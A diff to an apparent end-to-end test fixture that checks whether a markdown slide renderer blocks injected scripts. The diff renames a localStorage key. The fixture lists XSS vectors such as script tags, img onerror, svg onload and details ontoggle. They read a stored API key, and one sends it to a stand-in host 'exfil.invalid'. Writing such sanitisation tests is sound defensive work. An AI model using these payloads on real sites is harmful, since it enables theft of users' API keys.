@@ -11,12 +11,12 @@ export const SEEDED_KEY = 'sk-or-e2e-isolation-canary';
 /** The host the image vectors beacon to; route it in the spec and count hits. */
 export const BEACON_HOST = 'https://exfil.invalid';
 
-const leak = (tag: string) => `(top.opener||top).__byokLeak=((top.opener||top).__byokLeak||[]).concat('${tag}:'+localStorage.getItem('lattice-db-or-key'))`;
+const leak = (tag: string) => `(top.opener||top).__byokLeak=((top.opener||top).__byokLeak||[]).concat('${tag}:'+localStorage.getItem('feybon-db-or-key'))`;
 
 /** The vectors, as markdown lines (a slide body). */
 export const HOSTILE_LINES = [
 	`<script>${leak('script')}</script>`,
-	`<img src="x" onerror="${leak('img-onerror')};new Image().src='${BEACON_HOST}/?k='+localStorage.getItem('lattice-db-or-key')">`,
+	`<img src="x" onerror="${leak('img-onerror')};new Image().src='${BEACON_HOST}/?k='+localStorage.getItem('feybon-db-or-key')">`,
 	`<svg onload="${leak('svg-onload')}"><circle r="1"/></svg>`,
 	`<svg><script>${leak('svg-script')}</script></svg>`,
 	`<details open ontoggle="${leak('details-ontoggle')}"><summary>s</summary>x</details>`,
